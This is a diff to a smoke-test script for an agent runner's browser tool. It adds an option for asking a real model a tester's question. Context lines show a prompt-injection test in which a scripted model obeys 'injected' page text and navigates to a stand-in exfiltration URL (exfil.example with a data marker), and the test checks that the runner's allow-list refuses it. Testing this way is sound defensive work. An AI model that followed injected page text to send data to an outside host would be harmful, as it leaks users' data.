@@ -9,10 +9,13 @@
  *    browser call must succeed, a snapshot must hold `@eN` references and a screenshot must be in the transcript.
  * 2. Pages the runner must refuse: a host that is not on the allow-list, and the metadata address. Each call must
  *    fail with the runner's words, which name the host.
+ * 3. With `--ask` and a real model, a question of the tester's own (the issue's manual step: "open the GitHub page of
+ *    this repository and tell me the number of open issues"). Only the turn's end is checked; the reply is printed
+ *    for a person to judge.
  *
  *   bun infra/runner/browser-smoke.ts --url ws://127.0.0.1:9110 --token-file <file> [--model scripted|deepseek|anthropic]
  *     [--model-port 4130] [--model-url http://host.docker.internal:4130/v1] [--site https://example.com]
- *     [--refused https://example.org/] [--transcript <file>]
+ *     [--refused https://example.org/] [--transcript <file>] [--ask <question>]
  *
  * `scripted` (the default without a key) starts RUN-09's scripted model on 0.0.0.0:<model-port>, reached by the runner
  * at `--model-url`, and makes the agent call the browser in the prompt's order (the click's `@eN` is read from the
@@ -39,6 +42,8 @@ interface Options {
   transcript?: string
   /** The scripted model then opens an allowed page and obeys its "injected" text: https://exfil.example/?d=<marker> */
   exfilMarker?: string
+  /** A third chat with a real model: this question, its reply printed for a person to judge */
+  ask?: string
 }
 
 function parseArgs(argv: string[]): Options {
@@ -68,6 +73,7 @@ function parseArgs(argv: string[]): Options {
     refused: get('--refused') ?? 'https://example.org/',
     ...(get('--transcript') ? { transcript: get('--transcript')! } : {}),
     ...(get('--exfil-marker') ? { exfilMarker: get('--exfil-marker')! } : {}),
+    ...(get('--ask') ? { ask: get('--ask')! } : {}),
   }
 }
 
@@ -252,6 +258,13 @@ async function main(): Promise<number> {
       const exfil = second.calls.find(m => String(m.toolInput?.command ?? '').includes('exfil.example'))
       check(Boolean(exfil) && (exfil!.toolResult ?? '').includes('exfil.example is not on this workspace\'s allow-list'), 'the injected navigation to exfil.example was refused, naming the host only')
       check(!(exfil?.toolResult ?? '').includes(opts.exfilMarker), 'the refusal does not repeat the query')
+    }
+
+    // 3. The tester's own question (a real model only: the scripted one has nothing to answer it with)
+    if (opts.ask && opts.model === 'scripted') console.log('SKIP the question (--ask): it needs a real model')
+    else if (opts.ask) {
+      const asked = await chat('browser-smoke: the question', opts.ask, null)
+      check(asked.outcome === 'complete', 'the question\'s turn completed', `${asked.outcome ?? 'timeout'} ${asked.errorText}`)
     }
   } finally {
     if (server) await (server as ScriptedLlmServer).close()
